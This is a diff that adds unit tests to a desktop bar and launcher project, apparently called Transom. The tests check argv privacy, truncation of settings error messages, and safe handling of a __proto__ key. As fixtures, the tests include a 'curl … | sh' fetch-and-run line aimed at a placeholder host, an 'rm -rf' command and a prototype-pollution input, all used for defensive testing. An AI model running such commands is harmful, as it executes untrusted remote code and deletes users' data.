@@ -1141,6 +1141,28 @@ test("quick launch: a custom command never counts as the app it names", () => {
 })
 
 
+test("hosting: a summon's payload goes on the command line only when it isn't private", () => {
+  assert.strictEqual(H.argvPayload("omarchy.wifiqr", '{"iface":"wlan0","ssid":"Home network"}'), "{}", "the network's name stays off argv")
+  assert.strictEqual(H.argvPayload("omarchy.osd", '{"icon":"brightness","value":40}'), '{"icon":"brightness","value":40}')
+  assert.strictEqual(H.argvPayload("omarchy.menu", ""), "{}")
+  assert.strictEqual(H.argvPayload("constructor", '{"a":1}'), '{"a":1}', "no inherited key counts")
+})
+
+test("settings problems show values briefly, never a whole entry", () => {
+  const ql = S.parse({ id: "quicklaunch", apps: ["foot", { command: "curl example.invalid/secret-token | sh" }] }, Q.SETTINGS)
+  assert.deepStrictEqual(ql.problems, ["apps skipped entry 2 (an object)"])
+  const long = S.parse({ id: "tasks", combine: "x".repeat(80) }, M.SETTINGS)
+  assert.ok(long.problems[0].length < 120 && long.problems[0].includes("…"), long.problems[0])
+  const odd = S.parse({ id: "quicklaunch", apps: { command: "rm -rf ~/x" } }, Q.SETTINGS)
+  assert.ok(odd.problems.every((p) => !p.includes("rm ")), JSON.stringify(odd.problems))
+})
+
+test("reading transom.json: a __proto__ key is kept as a key, through a copy (a save)", () => {
+  const read = S.readLayout('{"__proto__":{"x":1},"center":[{"id":"tasks"}]}', ["left", "center", "right"])
+  assert.strictEqual(Object.getPrototypeOf(read.layout), Object.prototype)
+  assert.ok(JSON.parse(JSON.stringify(read.layout)).hasOwnProperty("__proto__"))
+})
+
 test("hosting: never Transom's own widget, on its own bar it would hide its way back (R1-H3)", () => {
   const catalogue = {
     "omarchy.network": { metadata: { displayName: "Network", firstParty: true } },
